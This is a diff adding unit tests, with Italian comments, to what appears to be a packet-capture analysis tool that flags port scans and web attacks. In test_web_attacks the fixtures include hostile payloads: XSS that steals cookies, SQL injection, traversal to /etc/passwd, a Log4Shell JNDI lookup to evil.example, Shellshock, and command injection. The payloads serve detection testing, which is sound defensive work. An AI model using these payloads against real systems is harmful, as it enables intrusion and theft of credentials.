@@ -841,6 +841,65 @@ class Tests(unittest.TestCase):
         self.assertEqual((out["10.8.8.8"]["severity"], out["10.8.8.8"]["dst"]), ("bassa", "10.0.0.50"))
         self.assertEqual((out["10.7.7.7"]["severity"], out["10.7.7.7"]["title"]), ("bassa", "Scansione di rete sulla porta 445: 30 host"))
 
+    def test_outbound_scans_from_my_hosts_are_softened(self):
+        import duckdb
+        import findings
+        db = duckdb.connect(":memory:")
+        db.execute('CREATE TABLE zeek_conn (ts DOUBLE, uid VARCHAR, "id.orig_h" VARCHAR, "id.resp_h" VARCHAR, "id.resp_p" INTEGER, proto VARCHAR, conn_state VARCHAR)')
+        db.executemany("INSERT INTO zeek_conn VALUES (?, ?, ?, ?, ?, ?, ?)",
+                       [(i, f"O{i}", "10.5.5.5", f"8.8.{i // 250}.{i % 250}", 443, "tcp", "S0") for i in range(600)] +  # mio host -> solo esterni
+                       [(i, f"I{i}", "10.6.6.6", f"10.0.{i // 250}.{i % 250}", 443, "tcp", "S0") for i in range(600)] +  # mio host -> interni
+                       [(i, f"X{i}", "9.9.9.9", f"10.0.{i // 250}.{i % 250}", 443, "tcp", "S0") for i in range(600)])  # esterno -> interni
+        findings.use_settings(None)
+        findings.SCAN_MIN = 20
+        try:
+            findings.SCAN_OUT = "normal"
+            normal = {f["src"]: f["severity"] for f in findings.scans(db)}
+            findings.SCAN_OUT = "lower"
+            lower = {f["src"]: f["severity"] for f in findings.scans(db)}
+            findings.SCAN_OUT = "ignore"
+            ignored = {f["src"]: f["severity"] for f in findings.scans(db)}
+        finally:
+            findings.SCAN_OUT = "lower"
+        self.assertEqual(sorted(normal), ["10.5.5.5", "10.6.6.6", "9.9.9.9"])
+        self.assertEqual(normal["10.5.5.5"], "alta")
+        self.assertEqual(lower["10.5.5.5"], "media")  # un livello in meno solo per l'uscita dal perimetro
+        self.assertEqual((lower["10.6.6.6"], lower["9.9.9.9"]), (normal["10.6.6.6"], normal["9.9.9.9"]))
+        self.assertNotIn("10.5.5.5", ignored)
+        self.assertIn("10.6.6.6", ignored)
+
+    def test_exposed_servers_and_outbound_list(self):
+        import duckdb
+        import findings
+        import settings
+        self.assertEqual(settings.parse_ports("80, 443,8000-8002"), [(80, 80), (443, 443), (8000, 8002)])
+        st = settings.State({"perimeter": [{"net": "10.0.0.0/8", "note": ""}], "trusted": [],
+                             "exposed": settings.clean_exposed([{"net": "10.0.0.5", "ports": "80,443", "note": "web"}, {"net": "10.0.0.9", "ports": "", "note": "tutto"}]),
+                             "outbound": [{"net": "10.5.5.5", "note": "uffici"}]})
+        self.assertTrue(st.is_exposed("10.0.0.5", 443))
+        self.assertFalse(st.is_exposed("10.0.0.5", 22))
+        self.assertTrue(st.is_exposed("10.0.0.9", 22))
+        self.assertFalse(st.is_exposed("10.0.0.7", 80))
+        db = duckdb.connect(":memory:")
+        db.execute('CREATE TABLE zeek_conn (ts DOUBLE, uid VARCHAR, "id.orig_h" VARCHAR, "id.resp_h" VARCHAR, "id.resp_p" INTEGER, proto VARCHAR, conn_state VARCHAR)')
+        rows = [(1, "a", "8.8.8.8", "10.0.0.5", 443, "tcp", "SF"), (2, "b", "8.8.8.8", "10.0.0.5", 22, "tcp", "SF"),
+                (3, "c", "8.8.4.4", "10.0.0.7", 80, "tcp", "SF")]
+        rows += [(10 + i, f"O{i}", "10.5.5.5", f"8.8.{i // 250}.{i % 250}", 443, "tcp", "S0") for i in range(600)]
+        db.executemany("INSERT INTO zeek_conn VALUES (?, ?, ?, ?, ?, ?, ?)", rows)
+        try:
+            findings.use_settings(st)
+            st.install(db)
+            findings.SCAN_MIN = 20
+            findings.SCAN_OUT = "normal"
+            titles = [f["title"] for f in findings.unlisted_inbound(db)]
+            self.assertEqual(len(titles), 2)
+            self.assertTrue(any("10.0.0.5:22" in t for t in titles) and any("10.0.0.7:80" in t for t in titles))
+            self.assertEqual([f for f in findings.scans(db) if f["src"] == "10.5.5.5"], [])  # in elenco uscita: mai scanner
+            findings.use_settings(settings.State({"perimeter": [], "trusted": []}))
+            self.assertEqual(list(findings.unlisted_inbound(db)), [])  # senza elenco nessun controllo
+        finally:
+            findings.use_settings(None)
+
     def test_type_rule_does_not_hide_critical(self):
         import triage
         res = {"items": [{"key": "a", "severity": "bassa", "src": "1.1.1.1", "title": "Scansione di porte: 30 porte provate"},
@@ -919,6 +978,60 @@ class Tests(unittest.TestCase):
         self.assertIn("comandi di shell", server["indicators"])
         self.assertEqual(ot["industrial"][0]["modbus.func_code"], "6")
         self.assertLessEqual(len(ai.compact([got, got, got], 2000)), 2000)
+
+    def test_web_attacks(self):
+        import webattacks
+        e = Ether(src="02:00:00:00:00:01", dst="02:00:00:00:00:02")
+        cli = e / IP(src="203.0.113.9", dst="10.0.0.80") / TCP(sport=4000, dport=80, flags="PA")
+        srv = e / IP(src="10.0.0.80", dst="203.0.113.9") / TCP(sport=80, dport=4000, flags="PA")
+        bodies = [b"GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1\r\nHost: x\r\n\r\n",                       # XSS codificato
+                  b"POST /comment HTTP/1.1\r\nHost: x\r\n\r\nmsg=<img src=x onerror=alert(document.cookie)>",             # XSS nel corpo
+                  b"GET /item?id=1%20UNION%20SELECT%20user,pass%20FROM%20users HTTP/1.1\r\n\r\n",
+                  b"GET /../../../../etc/passwd HTTP/1.1\r\n\r\n",
+                  b"GET / HTTP/1.1\r\nUser-Agent: ${jndi:ldap://evil.example/a}\r\n\r\n",
+                  b"GET /cgi-bin/x HTTP/1.1\r\nUser-Agent: () { :; }; /bin/bash -c 'id'\r\n\r\n",
+                  b"GET /?ip=1.1.1.1;cat%20/etc/passwd HTTP/1.1\r\nUser-Agent: sqlmap/1.7\r\n\r\n",
+                  b"GET /aoidjw?cookie=?cookie=mZjQ17NLXY8ZNBbJCS0O HTTP/1.1\r\nHost: 10.0.0.80\r\nOrigin: http://10.0.0.7\r\n\r\n",  # esfiltrazione
+                  b"GET /index.html HTTP/1.1\r\nHost: sito\r\nUser-Agent: Mozilla/5.0 (X11; Linux)\r\n\r\n"]  # lecito
+        pkts = [cli / b for b in bodies] + [srv / b"HTTP/1.1 200 OK\r\n\r\n<html><script>var a=1;</script></html>"]  # risposta lecita con <script>
+        for i, p in enumerate(pkts):
+            p.time = 100 + i
+        pcap = self.dir / "w.pcap"
+        wrpcap(str(pcap), pkts)
+        self.assertEqual([k for k, _ in webattacks.scan(bodies[-1], 80)], [])
+        engine.build_index(pcap, self.dir)
+        with duckdb.connect() as db:
+            found = findings.detect(db, self.dir / "packets.duckdb")
+        web = [f["title"] for f in found["items"] if f["category"] == "Attacchi web"]
+        for name in ("Cookie inviato", "XSS", "SQL injection", "Path traversal", "Log4Shell", "Shellshock", "Command injection", "Strumento di attacco web"):
+            self.assertTrue(any(t.startswith(name) for t in web), (name, web))
+        xss = [f for f in found["items"] if f["title"].startswith("XSS")][0]
+        self.assertNotIn("mZjQ17", " ".join(f["meaning"] for f in found["items"]))  # il cookie è oscurato
+        self.assertIn("2 richieste", xss["title"])  # query codificata + corpo POST
+        self.assertNotIn("<script>var a=1", " ".join(web))  # la risposta del server non conta
+        # l'IA chiede il payload con una parola, con ip+peer o senza argomenti: nessun uid necessario
+        import app as appmod
+        seen = []
+        items = [{"id": "P1", "title": "Scansione di porte", "category": "Ricognizione", "meaning": "", "uids": ["Cabcdefghijklmnop"],
+                  "packet_filter": {}, "triage": None},
+                 {"id": "P2", "title": "XSS: 2 richieste", "category": "Attacchi web", "meaning": "script", "uids": [],
+                  "packet_filter": {"ip": "203.0.113.9", "peer": "10.0.0.80", "proto": "tcp", "port": 80}, "triage": None}]
+        old_get, old_flow = appmod.get_findings, appmod.flow_payload
+        appmod.get_findings = lambda job: {"items": items}
+        appmod.flow_payload = lambda job, ip, peer, proto="", port=None: seen.append((ip, peer, proto, port)) or []
+        try:
+            appmod.read_payload("j", "xss")
+            appmod.read_payload("j", {"ip": "1.1.1.1", "peer": "2.2.2.2", "porta": 80, "protocollo": "TCP"})
+        finally:
+            appmod.get_findings, appmod.flow_payload = old_get, old_flow
+        self.assertEqual(seen, [("203.0.113.9", "10.0.0.80", "tcp", 80), ("1.1.1.1", "2.2.2.2", "tcp", 80)])
+        with duckdb.connect(str(self.dir / "packets.duckdb")) as old:  # indice creato prima del rilevatore
+            old.execute("DROP TABLE webhits")
+        self.assertTrue(engine.ensure_web_hits(pcap, self.dir / "packets.duckdb"))
+        self.assertFalse(engine.ensure_web_hits(pcap, self.dir / "packets.duckdb"))
+        with duckdb.connect() as db:
+            again = findings.detect(db, self.dir / "packets.duckdb")
+        self.assertEqual(web, [f["title"] for f in again["items"] if f["category"] == "Attacchi web"])
 
     def test_packet_rules(self):
         e = Ether(src="02:00:00:00:00:01", dst="02:00:00:00:00:02")
